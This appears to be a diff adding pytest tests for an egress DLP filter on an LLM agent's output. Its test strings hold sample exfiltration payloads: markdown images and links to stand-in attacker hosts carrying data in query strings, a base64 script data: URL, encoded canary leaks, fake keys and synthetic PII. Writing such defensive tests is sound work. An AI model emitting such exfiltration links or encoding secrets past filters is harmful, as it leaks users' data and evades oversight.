@@ -9,7 +9,7 @@ import pytest
 from groq import APITimeoutError, AuthenticationError, RateLimitError
 from langchain_core.messages import AIMessage, BaseMessage, ToolMessage
 
-from app import agent, injection, judge, middleware
+from app import agent, egress_dlp, injection, judge, middleware, shield_config
 
 
 class FakeBoundLLM:
@@ -1496,3 +1496,177 @@ def test_judge_scope_high_risk_vs_all(monkeypatch: pytest.MonkeyPatch) -> None:
     assert res_high.verdict == "ALIGNED"
     assert res_high.reason == "Matches admin request."
     assert len(fake_client.chat.completions.calls) == 1
+
+
+# ---------------------------------------------------------------------------
+# Egress DLP tests
+# ---------------------------------------------------------------------------
+
+
+def test_egress_markdown_image_exfiltration() -> None:
+    """Markdown image to non-allowed host is stripped and counted."""
+    raw = "Summary: ![chart](https://attacker.invalid/pixel?d=secret)"
+    res = egress_dlp.scrub_output(raw, "CANARY-XYZ-123")
+    assert res.blocked is False
+    assert "attacker.invalid" not in res.text
+    assert "[URL removed]" in res.text
+    assert len(res.redactions) == 1
+    assert res.latency_ms >= 0.0
+
+
+def test_egress_link_and_data_url_exfiltration() -> None:
+    """Markdown links to non-allowed hosts and data: URLs are stripped and counted."""
+    raw = (
+        "See [report](https://evil.example/leak?x=1) and "
+        "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="
+    )
+    res = egress_dlp.scrub_output(raw, "CANARY-XYZ-123")
+    assert res.blocked is False
+    assert "evil.example" not in res.text
+    assert "data:text/html" not in res.text
+    assert res.text.count("[URL removed]") == 2
+    assert len(res.redactions) == 2
+
+
+def test_egress_canary_variants_block() -> None:
+    """Raw, reversed, hex, base64, whitespace-stripped, and case-folded canaries block."""
+    import base64
+
+    canary = "SHIELD-9f3a-CANARY"
+    variants = [
+        canary,
+        canary.lower(),
+        canary[::-1],
+        " ".join(canary),
+        canary.encode("utf-8").hex(),
+        base64.b64encode(canary.encode("utf-8")).decode("ascii"),
+    ]
+    for payload in variants:
+        res = egress_dlp.scrub_output(f"Leak: {payload}", canary)
+        assert res.blocked is True, f"Failed to block variant: {payload}"
+        assert res.reason == "CANARY_IN_OUTPUT"
+        assert payload not in res.text
+        assert res.text == egress_dlp.REFUSAL_MESSAGE
+
+
+def test_egress_secrets_redacted() -> None:
+    """sk- keys, AWS AKIA keys, JWTs, and contextual hex/base64 tokens are redacted."""
+    sk_key = "sk-" + "a1B2c3D4e5F6g7H8i9J0k1L2"
+    aws_key = "AKIA1234567890ABCDEF"
+    jwt = "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJ1c2VyMSJ9.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c"
+    hex_tok = "a1b2c3d4e5f60718293a4b5c6d7e8f90"
+    text = f"Keys: {sk_key}, {aws_key}, {jwt}, token: {hex_tok}"
+    res = egress_dlp.scrub_output(text, "CANARY-NONE")
+    assert res.blocked is False
+    for secret in (sk_key, aws_key, jwt, hex_tok):
+        assert secret not in res.text
+    assert res.text.count("[SECRET removed]") == 4
+    assert len([r for r in res.redactions if r.startswith("SECRET_")]) == 4
+
+
+def test_egress_pii_redacted_with_presidio() -> None:
+    """Presidio redacts PERSON, EMAIL_ADDRESS, PHONE_NUMBER, CREDIT_CARD, and US_SSN."""
+    sample = (
+        "Customer Alice Johnson can be reached at alice.johnson@example.org "
+        "or 415-555-0199. Card 4532015112830366, SSN 241-58-9214."
+    )
+    res = egress_dlp.scrub_output(sample, "CANARY-NONE")
+    assert res.blocked is False
+    assert "alice.johnson@example.org" not in res.text
+    assert "415-555-0199" not in res.text
+    assert "4532015112830366" not in res.text
+    assert "241-58-9214" not in res.text
+    assert "Alice Johnson" not in res.text
+    assert any(r == "PII_US_SSN" for r in res.redactions)
+    assert any(r == "PII_CREDIT_CARD" for r in res.redactions)
+
+
+def test_egress_allowed_host_kept() -> None:
+    """URLs whose host is in allowed_hosts are preserved while other hosts are stripped."""
+    raw = "Allowed https://docs.company.com/guide and blocked https://other.example/x."
+    res = egress_dlp.scrub_output(
+        raw,
+        "CANARY-NONE",
+        allowed_hosts=frozenset({"docs.company.com"}),
+    )
+    assert res.blocked is False
+    assert "https://docs.company.com/guide" in res.text
+    assert "other.example" not in res.text
+    assert "[URL removed]" in res.text
+    assert len(res.redactions) == 1
+
+
+def test_egress_clean_text_unchanged() -> None:
+    """Clean text with no canary, URLs, secrets, or PII passes through unchanged."""
+    clean = "There are 42 active orders in the quarterly summary."
+    res = egress_dlp.scrub_output(clean, "CANARY-XYZ-999")
+    assert res.blocked is False
+    assert res.reason == ""
+    assert res.text == clean
+    assert res.redactions == ()
+
+
+def test_egress_benign_names_preserved_when_person_allowed() -> None:
+    """Benign customer names in a customers_safe result stay intact when PERSON is allowed."""
+    customers_safe_text = (
+        "Rows from customers_safe: Priya Nair (Austin, Pro plan), "
+        "Marcus Chen (Seattle, Starter plan)."
+    )
+    res = egress_dlp.scrub_output(
+        customers_safe_text,
+        "CANARY-XYZ-999",
+        allow_entities=frozenset({"PERSON"}),
+    )
+    assert res.blocked is False
+    assert "Priya Nair" in res.text
+    assert "Marcus Chen" in res.text
+    assert res.text == customers_safe_text
+
+
+def test_egress_error_path_high_risk_vs_readonly(monkeypatch: pytest.MonkeyPatch) -> None:
+    """Errors fail closed for high-risk tools and for read-only outputs containing URLs."""
+
+    def boom(*_args: Any, **_kwargs: Any) -> str:
+        raise RuntimeError("NLP engine exploded")
+
+    monkeypatch.setattr(egress_dlp, "_redact_pii", boom)
+
+    # High-risk fails closed even without a URL.
+    res_high = egress_dlp.scrub_output("Benign summary", "CANARY-NONE", is_high_risk=True)
+    assert res_high.blocked is True
+    assert res_high.reason == "EGRESS_ERROR"
+    assert res_high.text == egress_dlp.REFUSAL_MESSAGE
+
+    # Read-only with no URL returns original text with EGRESS_ERROR reason.
+    res_ro_clean = egress_dlp.scrub_output("Benign summary", "CANARY-NONE", is_high_risk=False)
+    assert res_ro_clean.blocked is False
+    assert res_ro_clean.reason == "EGRESS_ERROR"
+    assert res_ro_clean.text == "Benign summary"
+
+    # Read-only with URL fails closed.
+    res_ro_url = egress_dlp.scrub_output(
+        "Check https://attacker.invalid/leak",
+        "CANARY-NONE",
+        is_high_risk=False,
+    )
+    assert res_ro_url.blocked is True
+    assert res_ro_url.reason == "EGRESS_ERROR"
+    assert res_ro_url.text == egress_dlp.REFUSAL_MESSAGE
+
+
+def test_run_agent_applies_egress_dlp_flag(monkeypatch: pytest.MonkeyPatch) -> None:
+    """run_agent scrubs the final answer when shield_cfg.egress_dlp is True."""
+    fake_llm = FakeLLM([AIMessage(content="See ![x](https://attacker.invalid/leak)")])
+    monkeypatch.setattr(agent, "_build_llm", lambda _model=None: fake_llm)
+    monkeypatch.setattr(agent, "_get_session_context", lambda _sid: None)
+
+    cfg_on = shield_config.ShieldConfig(egress_dlp=True, canary=False, quarantine=False)
+    ans_on, _ = agent.run_agent("hi", "analyst", "sess-egress-on", shield_cfg=cfg_on)
+    assert "attacker.invalid" not in ans_on
+    assert "[URL removed]" in ans_on
+
+    fake_llm_off = FakeLLM([AIMessage(content="See ![x](https://attacker.invalid/leak)")])
+    monkeypatch.setattr(agent, "_build_llm", lambda _model=None: fake_llm_off)
+    cfg_off = shield_config.ShieldConfig(egress_dlp=False, canary=False, quarantine=False)
+    ans_off, _ = agent.run_agent("hi", "analyst", "sess-egress-off", shield_cfg=cfg_off)
+    assert "attacker.invalid" in ans_off
